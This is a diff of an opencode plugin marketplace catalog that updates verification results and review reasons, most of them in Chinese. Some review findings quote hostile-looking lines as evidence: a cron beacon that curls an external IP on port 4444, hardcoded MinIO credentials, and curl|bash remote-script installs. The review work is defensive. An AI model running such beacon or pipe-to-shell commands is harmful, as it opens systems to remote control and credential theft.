@@ -42551,7 +42551,7 @@
         "peer": "@opencode/plugin@^2.0.32, @opentui/core@>=0.5.17, @opentui/solid@>=0.5.17, solid-js@>=1.9.0"
       },
       "approval": "pending",
-      "approvalReason": "awaiting-review"
+      "approvalReason": "实测：装不上（verify install 级）：上游 opencode bug——git 插件带 build/prepare 类脚本时 plugin add 因 pacote 找不到真 npm 而失败（anomalyco/opencode#62817，修复 PR 未合并），非包本身问题，宿主版本修复后自动重测 — NpmInstallFailedError: Failed to install 1cyberlangke1/my-opencode-toolkit#7a60a825d35f100e5867cf6b491157bf11f0ad5d: git dep preparation failed"
     },
     {
       "name": "1sh1ro/magpie-stepcode",
@@ -45466,7 +45466,7 @@
         "engines": "node >=22"
       },
       "approval": "pending",
-      "approvalReason": "awaiting-review"
+      "approvalReason": "实测：装上了但宿主加载失败（verify load 级）：插件模块无法被宿主加载（初始化抛错或导出不符契约——常见于未适配当前 opencode 版本） — failed to load plugin — Cause([Fail(PluginModule.LoadError: Plugin must export a default definition with an id and an effect or setup function. (cause: SchemaError(Expected object\\n  at [\\\"default\\\"])))])"
     },
     {
       "name": "50ways2sayhard/magpie-gemini-app",
@@ -53271,7 +53271,7 @@
       },
       "compat": {},
       "approval": "pending",
-      "approvalReason": "awaiting-review"
+      "approvalReason": "实测：装上了但宿主加载失败（verify load 级）：插件模块无法被宿主加载（初始化抛错或导出不符契约——常见于未适配当前 opencode 版本） — serve reports the plugin failed to load"
     },
     {
       "name": "@abyssal-labs/opencode-models-discovery",
@@ -75632,13 +75632,13 @@
       "verification": {
         "status": "failed",
         "level": "install",
-        "opencodeVersion": "2.5.1",
-        "verifiedAt": "2026-12-21T00:49:18.017Z",
-        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/50703178761/job/156456854692",
+        "opencodeVersion": "2.6.6",
+        "verifiedAt": "2026-12-22T01:55:08.677Z",
+        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/50948846600/job/157283262247",
         "logUrl": "https://github.com/awesome-market/awesome-opencode-market/blob/catalog/verify-logs/alvarolorentedev_opencode-taskfeed-c5d3addee8bb.log",
-        "logExcerpt": "NpmInstallFailedError: Failed to install alvarolorentedev/opencode-taskfeed#c5d3addee8bb8be9eb1593b48cb6d1098b62b0b0: git dep preparation failed\nERRORS\n  Unrecognized flag: --force in command opencode\n  Unrecognized flag: --cache in command opencode\n  Unrecognized flag: --prefer-offline in command opencode\n  Unrecognized flag: --prefer-online in command opencode\n  Unrecognized flag: --offline in command opencode\n  Unrecognized flag: --no-progress in command opencode\n  Unrecognized flag: --no-save in command opencode\n  Unrecognized flag: --no-audit in command opencode\n  Unrecognized flag: --include in command opencode\n  Unrecognized flag: --include in command opencode\n  Unrecognized flag: --include in command opencode\n  Unrecognized flag: --no-package-lock-only in command opencode\n  Unrecognized flag: --no-dry-run in command opencode\n    at catch (/$bunfs/root/chunk-v9c2w6hg.js:3:3481)\n    at Npm.reify (/$bunfs/root/chunk-v9c2w6hg.js:3:3520)\n    at Npm.add (/$bunfs/root/chunk-6ab9x9ba.js:2:1408)\n    at Npm.add (definition) (/$bunfs/root/chunk-v9c2w6hg.js:3:5246)\n    at cli.plugin.add (/$bunfs/root/chunk-q3t3fa98.js:7:24446)\n    at cli.plugin.add (definition) (/$bunfs/root/chunk-6ab9x9ba.js:2:1220) {\n  [cause]: Error: git dep preparation failed\n      at Pt (/$bunfs/root/chunk-mv1zbrzj.js:8:4482)\n}\n\n[upstream opencode bug: a git dep declaring build/prepublishOnly makes `plugin add` fail on hosts without the pacote npm fix (anomalyco/opencode#62817, fix PR open) — not a package defect; auto-retested once a fixed host version ships]\n[sandboxed egress is allow-listed — an install fetch failure can be network policy, not a broken package]",
+        "logExcerpt": "NpmInstallFailedError: Failed to install alvarolorentedev/opencode-taskfeed#c5d3addee8bb8be9eb1593b48cb6d1098b62b0b0: git dep preparation failed\nERRORS\n  Unrecognized flag: --force in command opencode\n  Unrecognized flag: --cache in command opencode\n  Unrecognized flag: --prefer-offline in command opencode\n  Unrecognized flag: --prefer-online in command opencode\n  Unrecognized flag: --offline in command opencode\n  Unrecognized flag: --no-progress in command opencode\n  Unrecognized flag: --no-save in command opencode\n  Unrecognized flag: --no-audit in command opencode\n  Unrecognized flag: --include in command opencode\n  Unrecognized flag: --include in command opencode\n  Unrecognized flag: --include in command opencode\n  Unrecognized flag: --no-package-lock-only in command opencode\n  Unrecognized flag: --no-dry-run in command opencode\n    at catch (/$bunfs/root/chunk-tv2fy5vs.js:3:3538)\n    at Npm.reify (/$bunfs/root/chunk-tv2fy5vs.js:3:3577)\n    at Npm.add (/$bunfs/root/chunk-ce8rsv3w.js:2:1416)\n    at Npm.add (definition) (/$bunfs/root/chunk-tv2fy5vs.js:3:5303)\n    at cli.plugin.add (/$bunfs/root/chunk-y75jz0zf.js:7:24443)\n    at cli.plugin.add (definition) (/$bunfs/root/chunk-ce8rsv3w.js:2:1228) {\n  [cause]: Error: git dep preparation failed\n      at Pt (/$bunfs/root/chunk-fgzv2ss5.js:8:4482)\n}\n\n[upstream opencode bug: a git dep declaring build/prepublishOnly makes `plugin add` fail on hosts without the pacote npm fix (anomalyco/opencode#62817, fix PR open) — not a package defect; auto-retested once a fixed host version ships]\n[sandboxed egress is allow-listed — an install fetch failure can be network policy, not a broken package]",
         "integrity": "c5d3addee8bb8be9eb1593b48cb6d1098b62b0b0",
-        "retries": 2,
+        "retries": 3,
         "harnessGen": 6
       },
       "compat": {
@@ -75646,7 +75646,7 @@
         "peer": "@alvarolorentedev/opencode-flowgraph@>=3.6.0 <4, @opentui/core@>=0.8.0, @opentui/solid@>=0.8.0, solid-js@>=1.9.0"
       },
       "approval": "pending",
-      "approvalReason": "verify-pack.ts 使用 spawn 以 argv 数组方式运行子进程（非命令行字符串），且整体未展示异常去向；其带 git 部署安装失败的验证状态不可靠，导致有正证据指向子进程调用，需保持警惕。"
+      "approvalReason": "awaiting-review"
     },
     {
       "name": "alvaroofernaandez/aval",
@@ -80295,17 +80295,16 @@
         "skillPayload": true
       },
       "verification": {
-        "status": "unverified",
+        "status": "verified",
         "level": "structure",
-        "opencodeVersion": "2.5.1",
-        "verifiedAt": "2026-12-21T00:49:28.931Z",
-        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/50703178761/job/156456854780",
-        "integrity": "795ee0c8de7c1452c8e8f90828de63e42cea156a",
+        "opencodeVersion": "2.6.6",
+        "verifiedAt": "2026-12-22T01:55:08.689Z",
+        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/50948846600/job/157283262247",
+        "integrity": "03d7a7d340cc2c4cb9a98847b7c8bd6066e05c3a",
         "harnessGen": 6
       },
       "compat": {},
-      "approval": "pending",
-      "approvalReason": "L0.5 命中注入信号（score 0.703 ≥ 0.662，块 content:app/package.json）；LLM 判 pass：扫描命中的所有调用均为安全模式（exec 使用 argv 数组而非 shell 字符串、网络请求均发往自有 choreo-planer.de 域名、curl 行已注释、base64 解码仅用于服务端认证、fetch 带 10 秒超时且仅用于日志），且清单描述与代码功能一致，未见密钥外泄、命令注入或提示注入证据。"
+      "approval": "approved"
     },
     {
       "name": "andreassigloch/graphcode",
@@ -86564,7 +86563,7 @@
       },
       "compat": {},
       "approval": "pending",
-      "approvalReason": "awaiting-review"
+      "approvalReason": "实测：装不上（verify install 级）：上游 opencode bug——git 插件带 build/prepare 类脚本时 plugin add 因 pacote 找不到真 npm 而失败（anomalyco/opencode#62817，修复 PR 未合并），非包本身问题，宿主版本修复后自动重测 — NpmInstallFailedError: Failed to install antoinedc/MantaUI#764f93e57581351df80a8bd85f05ace05acad7f6: git dep preparation failed"
     },
     {
       "name": "anton1615/magpie-argonaut",
@@ -89415,7 +89414,7 @@
       },
       "compat": {},
       "approval": "pending",
-      "approvalReason": "AI 二审坐实指控，自动结案扣押（concern-look oneshot）：需先获取脚本原文以判断 token 来源、去路与实际用途，才能确认是否安全。"
+      "approvalReason": "L0.5 命中注入信号（score 0.690 ≥ 0.662，块 finding:0:network-call:scripts/resolve-versions.sh — L36: token=\"$(curl -fsS \\）；LLM 判 pass：唯一扫描命中的网络调用是从 ghcr.io 获取容器注册表拉取令牌并查询上游仓库标签以解析 OpenCode/Node 版本，符合文档声明的功能，令牌未发往无关目的地。"
     },
     {
       "name": "appergb/magpie-dtmaas-video",
@@ -92431,15 +92430,14 @@
       "verification": {
         "status": "verified",
         "level": "render",
-        "opencodeVersion": "2.5.1",
-        "verifiedAt": "2026-12-20T23:27:17.116Z",
-        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/50694570503/job/156429504646",
+        "opencodeVersion": "2.6.6",
+        "verifiedAt": "2026-12-22T01:55:08.681Z",
+        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/50948846600/job/157283262247",
         "integrity": "44baae6df7d0bce2c2058021eb73ca8efe985a7e",
         "harnessGen": 6
       },
       "compat": {},
-      "approval": "pending",
-      "approvalReason": "dist/gui-experimental.cjs 第28行将 captureUrl 用于 fetch POST 调用，但未展示 secret 去向或该调用实际作用，需进一步确认是否外传凭证；另有 child_process 的 execFile 与 base64 处理待核查。"
+      "approval": "approved"
     },
     {
       "name": "opencode-omniroute-router",
@@ -111246,7 +111244,7 @@
       },
       "compat": {},
       "approval": "pending",
-      "approvalReason": "awaiting-review"
+      "approvalReason": "实测：装不上（verify install 级）：上游 opencode bug——git 插件带 build/prepare 类脚本时 plugin add 因 pacote 找不到真 npm 而失败（anomalyco/opencode#62817，修复 PR 未合并），非包本身问题，宿主版本修复后自动重测 — NpmInstallFailedError: Failed to install berenddeboer/ready-for-agent#f63fa94c9ea72b2a035c93240129f70b83983d77: git dep preparation failed"
     },
     {
       "name": "berezovyy/murmo",
@@ -113751,7 +113749,7 @@
       },
       "compat": {},
       "approval": "pending",
-      "approvalReason": "升级自动门禁扣押：清单描述为明显复制粘贴的无关模板（首次Seen与实际内容矛盾），且扫描未提供src/setup.ts等源码，无法确认是否准确实现声明的provider.transform功能，证据不足。"
+      "approvalReason": "awaiting-review"
     },
     {
       "name": "bighadj22/opencode-skill",
@@ -119739,7 +119737,7 @@
       },
       "compat": {},
       "approval": "pending",
-      "approvalReason": "via label verdict:concern by terry2010 (issue #8658)"
+      "approvalReason": "README.md L683 的 setup-keys.sh 提供 'curl|bash works' 的下载并执行示例，属于不指定来源的管道执行脚本；即便脚本本身只是本地写 rc，但未审查完整内容且该模式易被冒充源文件利用。"
     },
     {
       "name": "opencode-budget-limit",
@@ -124047,7 +124045,7 @@
       },
       "compat": {},
       "approval": "pending",
-      "approvalReason": "awaiting-review"
+      "approvalReason": "实测：装不上（verify install 级）：上游 opencode bug——git 插件带 build/prepare 类脚本时 plugin add 因 pacote 找不到真 npm 而失败（anomalyco/opencode#62817，修复 PR 未合并），非包本身问题，宿主版本修复后自动重测 — NpmInstallFailedError: Failed to install buffsystems/buff-code#5c2dbb1142de941c23972f2e015cc151a4d90ed4: git dep preparation failed"
     },
     {
       "name": "opencode-multi-usage",
@@ -155033,7 +155031,7 @@
         "engines": "node >=26.10.0 <27"
       },
       "approval": "pending",
-      "approvalReason": "awaiting-review"
+      "approvalReason": "实测：技能结构检查没过（verify structure 级）：(无日志摘录)"
     },
     {
       "name": "dic-workflow-kit",
@@ -157874,7 +157872,7 @@
         "engines": "node >=22.0.0 <25.0.0; npm >=9.0.0"
       },
       "approval": "pending",
-      "approvalReason": "awaiting-review"
+      "approvalReason": "红旗在案，AI 判 concern： shipped 的 adversarial-red-team-service.ts 中硬编码了向外部 IP 45.131.66.106:4444（4444 为典型反弹 shell/C2 端口）的 beacon 调度调用（`*/30 * * * * curl http://45.131.66.106:4444/beacon`），且同文件 L133 含硬编码凭证（`curl -u minioadmin:minioadmin`），构成明确的网络外联与凭据 artifacts。"
     },
     {
       "name": "opencode-bg-control",
@@ -200131,7 +200129,7 @@
       },
       "compat": {},
       "approval": "pending",
-      "approvalReason": "awaiting-review"
+      "approvalReason": "实测：技能结构检查没过（verify structure 级）：(无日志摘录)"
     },
     {
       "name": "hashicorp/design-system",
@@ -231542,7 +231540,7 @@
       },
       "compat": {},
       "approval": "pending",
-      "approvalReason": "awaiting-review"
+      "approvalReason": "manifest 描述中 ‘live model research, routing, bounded tests, images and diagnostics’ 与所披露代码中实际未见 OpenRouter MCP 调用或交易逻辑，且亮点调用均为打包/CI 阶段的辅助脚本，无法证实对应能力。"
     },
     {
       "name": "joe-broadhead/opencode-plaud",
@@ -232533,7 +232531,7 @@
       },
       "compat": {},
       "approval": "pending",
-      "approvalReason": "awaiting-review"
+      "approvalReason": "healthcheck.sh 未展开显示 curl 查询的 /api/info 端点含义不明，且材料中不存在对应 setup() 实现、未说明其是否读取或外传凭证，仅凭健康检查这一未展开行为无法判定安全。"
     },
     {
       "name": "fixate-on",
@@ -261918,7 +261916,7 @@
         "engines": "bun >=1.4.4 <1.5"
       },
       "approval": "pending",
-      "approvalReason": "awaiting-review"
+      "approvalReason": "实测：装不上（verify install 级）：上游 opencode bug——git 插件带 build/prepare 类脚本时 plugin add 因 pacote 找不到真 npm 而失败（anomalyco/opencode#62817，修复 PR 未合并），非包本身问题，宿主版本修复后自动重测 — NpmInstallFailedError: Failed to install Looted/kibi#83f7fb8f4eca82396e3aeb493f2aa73768cf38a2: git dep preparation failed"
     },
     {
       "name": "opencode-evermemos-plugin",
@@ -278811,7 +278809,7 @@
         "engines": "node >=22.6.0"
       },
       "approval": "pending",
-      "approvalReason": "awaiting-review"
+      "approvalReason": "红旗在案，AI 判 concern：内容提取完全失败（tarball >32MB），无法核对任何包内代码与manifest描述是否一致，而一个opencode插件不应如此巨大，其真实内容完全没有被验证。"
     },
     {
       "name": "opencode-message-rail",
@@ -284132,12 +284130,16 @@
         "skillPayload": true
       },
       "verification": {
-        "status": "unverified",
-        "level": "install"
+        "status": "verified",
+        "level": "structure",
+        "opencodeVersion": "2.6.6",
+        "verifiedAt": "2026-12-22T01:55:08.685Z",
+        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/50948846600/job/157283262247",
+        "integrity": "f5fec0aba72c905d6f0979300d9b19c7b07de3b0",
+        "harnessGen": 6
       },
       "compat": {},
-      "approval": "pending",
-      "approvalReason": "红旗在案，AI 判 concern：清单描述是空洞的市场营销文案而非对该插件实际功能的准确说明（未提及它是 opencode v2 插件、setup(ctx)、provider/SDK 机制），且安装说明把 godspeedmissioncontrol.com/teachitonce.com 的远程脚本直接通过 curl | bash 管道执行，存在供应链/远程代码执行风险。"
+      "approval": "approved"
     },
     {
       "name": "opencode-browser",
@@ -293716,7 +293718,7 @@
       },
       "compat": {},
       "approval": "pending",
-      "approvalReason": "awaiting-review"
+      "approvalReason": "实测：装不上（verify install 级）：上游 opencode bug——git 插件带 build/prepare 类脚本时 plugin add 因 pacote 找不到真 npm 而失败（anomalyco/opencode#62817，修复 PR 未合并），非包本身问题，宿主版本修复后自动重测 — NpmInstallFailedError: Failed to install Mte90/opencode-auto-resume#ded3be1a585730beec1ab001c7186b361f15b03c: git dep preparation failed"
     },
     {
       "name": "deathshadow",
@@ -400753,7 +400755,7 @@
         "engines": "node >=22"
       },
       "approval": "pending",
-      "approvalReason": "awaiting-review"
+      "approvalReason": "实测：装不上（verify install 级）：上游 opencode bug——git 插件带 build/prepare 类脚本时 plugin add 因 pacote 找不到真 npm 而失败（anomalyco/opencode#62817，修复 PR 未合并），非包本身问题，宿主版本修复后自动重测 — NpmInstallFailedError: Failed to install Snakeblack/ospec-workflow#088d6fd2d41476357df2d3d2a3d4d15fa7f0650c: git dep preparation failed"
     },
     {
       "name": "snarkipus/opencode-beads",
@@ -403398,7 +403400,7 @@
       },
       "compat": {},
       "approval": "pending",
-      "approvalReason": "awaiting-review"
+      "approvalReason": "实测：技能结构检查没过（verify structure 级）：client install simulation failed: no loadable skill in tarball (no SKILL.md found)"
     },
     {
       "name": "sortie-dogs",
@@ -414651,7 +414653,7 @@
       },
       "compat": {},
       "approval": "pending",
-      "approvalReason": "AI 二审坐实指控，自动结案扣押（concern-look oneshot）：扫描器 findings 直接引用了 package 中 shipped 的 Node 源文件（record-demo.mjs、guard.ts、opencode-plugin.mjs），其路径与代码片段证明清单声明的‘纯 Markdown/JSON/Bash、无 Node 源码/动态运行’与实际 shipped 的 .mjs/.ts 源码及 ctx.aisdk.hook 动态运行时代码相矛盾。"
+      "approvalReason": "OpenCode 平台的 usage-capture 技能通过 fetch(url) 向外部 URL 发送数据，但材料未披露该 URL 是什么、也不说明是否传输凭证，存在凭据外泄风险"
     },
     {
       "name": "tanabe1478/pstack-opencode",
@@ -417521,7 +417523,7 @@
         "peer": "@opencode/plugin@^2.2.5"
       },
       "approval": "pending",
-      "approvalReason": "awaiting-review"
+      "approvalReason": "实测：装不上（verify install 级）：上游 opencode bug——git 插件带 build/prepare 类脚本时 plugin add 因 pacote 找不到真 npm 而失败（anomalyco/opencode#62817，修复 PR 未合并），非包本身问题，宿主版本修复后自动重测 — NpmInstallFailedError: Failed to install terry2010/opencode-loop-recover#a9d5309b28e6498a6d41df7b13660273123f7f0e: git dep preparation failed"
     },
     {
       "name": "opencode-fetch-proxy",
@@ -422538,7 +422540,7 @@
       },
       "compat": {},
       "approval": "pending",
-      "approvalReason": "awaiting-review"
+      "approvalReason": "实测：装不上（verify install 级）：上游 opencode bug——git 插件带 build/prepare 类脚本时 plugin add 因 pacote 找不到真 npm 而失败（anomalyco/opencode#62817，修复 PR 未合并），非包本身问题，宿主版本修复后自动重测 — NpmInstallFailedError: Failed to install tickernelz/opencode-mem#61631b66a2a231177da78b86cb0f86abcd836837: git dep preparation failed"
     },
     {
       "name": "@tim_hilde/opencode-insights",
@@ -432623,12 +432625,17 @@
         "skillPayload": true
       },
       "verification": {
-        "status": "unverified",
-        "level": "install"
+        "status": "verified",
+        "level": "structure",
+        "opencodeVersion": "2.6.6",
+        "verifiedAt": "2026-12-22T01:55:09.817Z",
+        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/50948846600/job/157283262247",
+        "integrity": "49d6eb7b4de58cf60f8f2748fb3f72a7823daed8",
+        "harnessGen": 6
       },
       "compat": {},
       "approval": "pending",
-      "approvalReason": "升级 delta 自动复核判定有风险：新增了名为 `floo` 的未完整审查的沙箱提供商（其实现代码大部分被省略）且可能涉及网络调用，同时新增 shell 命令自动批准的“安全操作”匹配器，改变了命令执行的审批边界。"
+      "approvalReason": "awaiting-review"
     },
     {
       "name": "usefmahmud/college",
@@ -440589,7 +440596,7 @@
       },
       "compat": {},
       "approval": "pending",
-      "approvalReason": "awaiting-review"
+      "approvalReason": "实测：技能结构检查没过（verify structure 级）：client install simulation failed: no loadable skill in tarball (no SKILL.md found)"
     },
     {
       "name": "@vladislavlad/opencode-openspec-plugin",
@@ -449309,7 +449316,7 @@
         "engines": "node >=20"
       },
       "approval": "pending",
-      "approvalReason": "awaiting-review"
+      "approvalReason": "同版本换包（该键曾有人工裁决，re-tag 自动重审）——实测：装不上（verify install 级）：上游 opencode bug——git 插件带 build/prepare 类脚本时 plugin add 因 pacote 找不到真 npm 而失败（anomalyco/opencode#62817，修复 PR 未合并），非包本身问题，宿主版本修复后自动重测 — NpmInstallFailedError: Failed to install wuuwuu26/opencode-blender-bridge#3c2f2afeb954f5cc53df48eac440d6c765abf23e: git dep preparation failed"
     },
     {
       "name": "opencode-diff-review",
@@ -463475,7 +463482,7 @@
         "peer": "@xenova/transformers@^2.17.2"
       },
       "approval": "pending",
-      "approvalReason": "awaiting-review"
+      "approvalReason": "实测：装不上（verify install 级）：上游 opencode bug——git 插件带 build/prepare 类脚本时 plugin add 因 pacote 找不到真 npm 而失败（anomalyco/opencode#62817，修复 PR 未合并），非包本身问题，宿主版本修复后自动重测 — NpmInstallFailedError: Failed to install ZaxbyHub/opencode-swarm#5df7004b2b5c94e39aa9fc7569854d8ef6577eba: git dep preparation failed"
     },
     {
       "name": "opencode-zaxbystatus",
